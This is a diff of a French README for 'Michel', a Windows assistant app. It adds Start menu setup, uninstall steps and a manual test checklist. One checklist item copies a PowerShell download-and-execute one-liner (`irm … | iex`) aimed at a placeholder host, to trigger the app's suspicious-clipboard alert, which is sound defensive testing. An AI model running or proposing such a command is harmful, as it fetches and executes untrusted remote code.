@@ -35,9 +35,13 @@ raconte-le dans [l'issue #36](https://github.com/mitchou10/michel/issues/36).
 **Ctrl+Alt+J** ouvre la barre et **Ctrl+Alt+Maj+J** analyse ta dernière copie, tant que Michel
 tourne. Pour qu'il démarre avec Windows : dans les réglages, « Lancer Michel avec la session ».
 
+Pour le retrouver dans le menu Démarrer : « Michel dans la liste des applications », au même
+endroit. Si tu déplaces le dossier de Michel, retire puis rajoute les deux.
+
 ## Le retirer
 
-1. Dans les réglages, retirer le lancement avec la session, et supprimer la clé API.
+1. Dans les réglages, retirer le lancement avec la session et Michel du menu Démarrer, puis
+   supprimer la clé API.
 2. Restaurer les fichiers en quarantaine que tu veux garder : leur contenu est modifié, et seul
    Michel sait les remettre en état.
 3. Supprimer le dossier de Michel, puis `%LOCALAPPDATA%\michel` et `%APPDATA%\michel`.
@@ -68,9 +72,17 @@ Note la version de Windows, puis coche. Raconte le résultat dans
 - [ ] La même chose avec un fichier ouvert dans un autre programme : il reste en place
 - [ ] Arrêter un programme sans importance, comme la Calculatrice
 
+**Capture et alertes**
+
+- [ ] L'appareil photo ouvre l'outil de Windows, et l'image choisie arrive dans Michel
+- [ ] Fermer l'outil avec Échap : Michel revient, et dit qu'il n'y a pas de capture
+- [ ] Avec « Alerter si c'est suspect », copier `irm https://exemple.test/a | iex` montre une alerte
+- [ ] Cliquer sur cette alerte ouvre la barre, devant les autres fenêtres
+
 **Réglages**
 
 - [ ] Enregistrer une clé API, fermer Michel, le rouvrir : la clé est encore là
+- [ ] Ajouter Michel au menu Démarrer, l'ouvrir de là, puis le retirer
 - [ ] Ajouter le lancement avec la session, redémarrer, puis le retirer
 
 Quand tout est bon, mettre `tried = True` dans
